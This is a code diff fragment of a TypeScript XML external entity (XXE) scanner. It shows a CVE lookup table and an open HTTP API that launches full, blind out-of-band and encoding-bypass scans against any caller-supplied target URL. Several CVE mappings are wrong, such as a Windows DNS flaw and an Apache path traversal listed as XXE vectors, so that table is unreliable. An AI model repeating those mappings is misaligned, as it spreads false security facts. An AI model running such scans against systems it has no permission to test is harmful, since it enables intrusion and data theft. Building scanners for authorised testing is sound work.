+  1645→      [XXEPayloadType.UTF16_ENCODED]: ['CVE-2016-3704'],
+  1646→      [XXEPayloadType.CONTENT_TYPE_XML]: ['CVE-2019-17571'],
+  1647→      [XXEPayloadType.CONTENT_TYPE_MODIFIED]: ['CVE-2020-1350'],
+  1648→      [XXEPayloadType.FILE_UPLOAD_SVG]: ['CVE-2020-1350', 'CVE-2019-17571'],
+  1649→      [XXEPayloadType.SOAP_ENVELOPE]: ['CVE-2017-9805', 'CVE-2019-17571'],
+  1650→      [XXEPayloadType.ERROR_BASED]: ['CVE-2022-23952'],
+  1651→      [XXEPayloadType.PHP_WRAPPER]: ['CVE-2019-11043', 'CVE-2021-41773'],
+  1652→      [XXEPayloadType.EXTERNAL_DTD]: ['CVE-2021-35218', 'CVE-2020-1350'],
+  1653→    };
+  1654→
+  1655→    return cveMap[payloadType] || [];
+  1656→  }
+  1657→
+  1658→  /**
+  1659→   * Get available payload types
+  1660→   */
+  1661→  static getPayloadTypes(): XXEPayloadType[] {
+  1662→    return Object.values(XXEPayloadType);
+  1663→  }
+  1664→
+  1665→  /**
+  1666→   * Get payload counts per type
+  1667→   */
+  1668→  static getPayloadCounts(): Record<XXEPayloadType, number> {
+  1669→    const db = new XXEPayloadDatabase();
+  1670→    const counts = {} as Record<XXEPayloadType, number>;
+  1671→
+  1672→    for (const [type, payloads] of db.getAll()) {
+  1673→      counts[type] = payloads.length;
+  1674→    }
+  1675→
+  1676→    return counts;
+  1677→  }
+  1678→}
+  1679→
+  1680→// ============================================================================
+  1681→// HTTP API Server - Production Implementation
+  1682→// ============================================================================
+  1683→
+  1684→/**
+  1685→ * Start the production-ready XXE Scanner API server
+  1686→ */
+  1687→function startServer(port: number = 3044): void {
+  1688→  const server = serve({
+  1689→    port,
+  1690→    async fetch(req: Request): Promise<Response> {
+  1691→      const url = new URL(req.url);
+  1692→
+  1693→      // CORS headers
+  1694→      const corsHeaders = {
+  1695→        'Access-Control-Allow-Origin': '*',
+  1696→        'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
+  1697→        'Access-Control-Allow-Headers': 'Content-Type, Authorization',
+  1698→        'Content-Type': 'application/json',
+  1699→      };
+  1700→
+  1701→      // Handle preflight
+  1702→      if (req.method === 'OPTIONS') {
+  1703→        return new Response(null, { status: 204, headers: corsHeaders });
+  1704→      }
+  1705→
+  1706→      try {
+  1707→        // Health check endpoint
+  1708→        if (url.pathname === '/health' || url.pathname === '/') {
+  1709→          return Response.json({
+  1710→            success: true,
+  1711→            data: {
+  1712→              service: 'XXE (XML External Entity) Vulnerability Scanner',
+  1713→              version: '2.0.0',
+  1714→              status: 'healthy',
+  1715→              uptime: process.uptime(),
+  1716→              port,
+  1717→              endpoints: [
+  1718→                'GET /health - Health check',
+  1719→                'GET /api/payload-types - List payload types',
+  1720→                'GET /api/payload-counts - Payload counts per type',
+  1721→                'POST /api/scan - Full vulnerability scan',
+  1722→                'POST /api/quick-scan - Quick scan (essential payloads)',
+  1723→                'POST /api/blind-scan - Blind/OOB focused scan',
+  1724→                'POST /api/encoding-scan - Encoding bypass scan',
+  1725→              ],
+  1726→              totalPayloads: new XXEPayloadDatabase().getTotalCount(),
+  1727→            },
+  1728→            timestamp: new Date().toISOString(),
+  1729→          }, { headers: corsHeaders });
+  1730→        }
+  1731→
+  1732→        // List payload types
+  1733→        if (url.pathname === '/api/payload-types') {
+  1734→          return Response.json({
+  1735→            success: true,
+  1736→            data: {
+  1737→              types: Object.values(XXEPayloadType),
+  1738→              descriptions: {
+  1739→                [XXEPayloadType.BASIC_FILE_READ]: 'Direct file read via entity injection',
+  1740→                [XXEPayloadType.PARAMETER_ENTITY]: 'Advanced parameter entity attacks',
+  1741→                [XXEPayloadType.BLIND_OOB_HTTP]: 'Out-of-band data exfiltration via HTTP/DNS',
+  1742→                [XXEPayloadType.BLIND_OOB_DNS]: 'DNS-based out-of-band detection',
+  1743→                [XXEPayloadType.UTF7_ENCODED]: 'UTF-7 encoding bypass payloads',
+  1744→                [XXEPayloadType.UTF16_ENCODED]: 'UTF-16 encoding bypass payloads',
+  1745→                [XXEPayloadType.CONTENT_TYPE_XML]: 'Standard XML content-type variations',
+  1746→                [XXEPayloadType.CONTENT_TYPE_MODIFIED]: 'Non-XML content-type bypass attempts',
+  1747→                [XXEPayloadType.FILE_UPLOAD_SVG]: 'SVG file upload XXE vectors',
+  1748→                [XXEPayloadType.SOAP_ENVELOPE]: 'SOAP envelope injection vectors',
+  1749→                [XXEPayloadType.ERROR_BASED]: 'Error message extraction vectors',
+  1750→                [XXEPayloadType.PHP_WRAPPER]: 'PHP wrapper exploitation vectors',
+  1751→                [XXEPayloadType.EXTERNAL_DTD]: 'External DTD inclusion vectors',
+  1752→              },
+  1753→            },
+  1754→            timestamp: new Date().toISOString(),
+  1755→          }, { headers: corsHeaders });
+  1756→        }
+  1757→
+  1758→        // Get payload counts
+  1759→        if (url.pathname === '/api/payload-counts') {
+  1760→          return Response.json({
+  1761→            success: true,
+  1762→            data: XXEScanner.getPayloadCounts(),
+  1763→            total: new XXEPayloadDatabase().getTotalCount(),
+  1764→            timestamp: new Date().toISOString(),
+  1765→          }, { headers: corsHeaders });
+  1766→        }
+  1767→
+  1768→        // Run full scan
+  1769→        if (url.pathname === '/api/scan' && req.method === 'POST') {
+  1770→          const body = await req.json() as XXEScannerConfig;
+  1771→
+  1772→          if (!body.targetUrl) {
+  1773→            return Response.json({
+  1774→              success: false,
+  1775→              error: 'targetUrl is required',
+  1776→              timestamp: new Date().toISOString(),
+  1777→            }, { status: 400, headers: corsHeaders });
+  1778→          }
+  1779→
+  1780→          console.log(`[XXE Scanner] Starting full scan on: ${body.targetUrl}`);
+  1781→
+  1782→          const scanner = new XXEScanner(body);
+  1783→          const result = await scanner.scan();
+  1784→
+  1785→          console.log(`[XXE Scan Complete] Tested ${result.totalPayloadsTested} payloads, found ${result.vulnerabilitiesFound} vulnerabilities`);
+  1786→
+  1787→          return Response.json({
+  1788→            success: true,
+  1789→            data: result,
+  1790→            timestamp: new Date().toISOString(),
+  1791→          }, { headers: corsHeaders });
+  1792→        }
+  1793→
+  1794→        // Quick scan
+  1795→        if (url.pathname === '/api/quick-scan' && req.method === 'POST') {
+  1796→          const body = await req.json() as XXEScannerConfig;
+  1797→
+  1798→          if (!body.targetUrl) {
+  1799→            return Response.json({
+  1800→              success: false,
+  1801→              error: 'targetUrl is required',
+  1802→              timestamp: new Date().toISOString(),
+  1803→            }, { status: 400, headers: corsHeaders });
+  1804→          }
+  1805→
+  1806→          console.log(`[XXE Scanner] Starting quick scan on: ${body.targetUrl}`);
+  1807→
+  1808→          const scanner = new XXEScanner(body);
+  1809→          const result = await scanner.quickScan();
+  1810→
+  1811→          return Response.json({
+  1812→            success: true,
+  1813→            data: result,
+  1814→            timestamp: new Date().toISOString(),
+  1815→          }, { headers: corsHeaders });
+  1816→        }
+  1817→
+  1818→        // Blind/OOB focused scan
+  1819→        if (url.pathname === '/api/blind-scan' && req.method === 'POST') {
+  1820→          const body = await req.json() as XXEScannerConfig;
+  1821→
+  1822→          if (!body.targetUrl) {
+  1823→            return Response.json({
+  1824→              success: false,
+  1825→              error: 'targetUrl is required',
+  1826→              timestamp: new Date().toISOString(),
+  1827→            }, { status: 400, headers: corsHeaders });
+  1828→          }
+  1829→
+  1830→          const blindConfig: XXEScannerConfig = {
+  1831→            ...body,
+  1832→            includePayloadTypes: [
+  1833→              XXEPayloadType.BLIND_OOB_HTTP,
+  1834→              XXEPayloadType.BLIND_OOB_DNS,
+  1835→              XXEPayloadType.PARAMETER_ENTITY,
+  1836→              XXEPayloadType.EXTERNAL_DTD,
+  1837→            ],
+  1838→          };
+  1839→
+  1840→          const scanner = new XXEScanner(blindConfig);
+  1841→          const result = await scanner.scan();
+  1842→
+  1843→          return Response.json({
+  1844→            success: true,
+  1845→            data: result,
+  1846→            timestamp: new Date().toISOString(),
+  1847→          }, { headers: corsHeaders });
+  1848→        }
+  1849→
+  1850→        // Encoding-focused scan
+  1851→        if (url.pathname === '/api/encoding-scan' && req.method === 'POST') {
+  1852→          const body = await req.json() as XXEScannerConfig;
+  1853→
+  1854→          if (!body.targetUrl) {
+  1855→            return Response.json({
+  1856→              success: false,
+  1857→              error: 'targetUrl is required',
+  1858→              timestamp: new Date().toISOString(),
+  1859→            }, { status: 400, headers: corsHeaders });
+  1860→          }
+  1861→
+  1862→          const encConfig: XXEScannerConfig = {
+  1863→            ...body,
+  1864→            includePayloadTypes: [
+  1865→              XXEPayloadType.UTF7_ENCODED,
+  1866→              XXEPayloadType.UTF16_ENCODED,
+  1867→              XXEPayloadType.CONTENT_TYPE_MODIFIED,
+  1868→            ],
+  1869→          };
+  1870→
+  1871→          const scanner = new XXEScanner(encConfig);
+  1872→          const result = await scanner.scan();
+  1873→
+  1874→          return Response.json({
+  1875→            success: true,
+  1876→            data: result,
+  1877→            timestamp: new Date().toISOString(),
+  1878→          }, { headers: corsHeaders });
+  1879→        }
+  1880→
+  1881→        // 404 for unknown routes
+  1882→        return Response.json({
+  1883→          success: false,
+  1884→          error: 'Endpoint not found',
+  1885→          availableEndpoints: [
+  1886→            'GET /health',
+  1887→            'GET /api/payload-types',
+  1888→            'GET /api/payload-counts',
+  1889→            'POST /api/scan',
+  1890→            'POST /api/quick-scan',
+  1891→            'POST /api/blind-scan',
+  1892→            'POST /api/encoding-scan',
+  1893→          ],
+  1894→          timestamp: new Date().toISOString(),
+  1895→        }, { status: 404, headers: corsHeaders });
+  1896→
+  1897→      } catch (error) {
+  1898→        console.error('[XXE Server Error]', error);
+  1899→        return Response.json({
+  1900→          success: false,
+  1901→          error: error instanceof Error ? error.message : 'Internal server error',
+  1902→          timestamp: new Date().toISOString(),
+  1903→        }, { status: 500, headers: corsHeaders });
+  1904→      }
+  1905→    },
+  1906→  });
+  1907→
+  1908→  console.log(`
+  1909→╔═══════════════════════════════════════════════════════════════╗
+  1910→║     XXE (XML External Entity) Vulnerability Scanner           ║
+  1911→║                                                               ║
+  1912→║     Version: 2.0.0 Production Ready                           ║
+  1913→║     Port: ${port.toString().padEnd(47)}║
+  1914→║     Total Payloads: ${new XXEPayloadDatabase().getTotalCount().toString().padEnd(43)}║
+  1915→║                                                               ║
+  1916→║     Endpoints:                                                ║
+  1917→║     GET  /health           - Service health                   ║
+  1918→║     GET  /api/payload-types - List payload types              ║
+  1919→║     GET  /api/payload-counts - Payload statistics             ║
+  1920→║     POST /api/scan          - Full vulnerability scan         ║
+  1921→║     POST /api/quick-scan    - Quick scan                      ║
+  1922→║     POST /api/blind-scan    - Blind/OOB focused scan          ║
+  1923→║     POST /api/encoding-scan - Encoding bypass scan            ║
+  1924→╚═══════════════════════════════════════════════════════════════╝
+  1925→  `);
+  1926→}
+  1927→
+  1928→// Start server when run directly
+  1929→const PORT = parseInt(process.env.PORT || '3044', 10);
+  1930→startServer(PORT);
+  1931→
+  1932→// Keep the process alive
+  1933→setInterval(() => {}, 1000);
+  1934→
+  1935→export default startServer;
+  1936→
